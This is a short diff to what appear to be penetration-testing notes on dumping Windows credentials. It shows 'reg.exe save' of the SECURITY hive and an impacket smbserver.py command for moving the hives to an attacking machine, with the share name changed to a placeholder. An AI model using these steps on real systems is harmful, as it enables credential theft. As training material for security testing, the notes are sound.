@@ -29,5 +29,5 @@ reg.exe save hklm\security C:\security.save
 - Use impacket's `smbserver.py` to get move the registry hives from the target to attacking machine
 
 ```bash
-sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support CompData /home/ltnbob/Documents/
+sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support <NAME TO GIVE SHARE> /home/ltnbob/Documents/
 ```
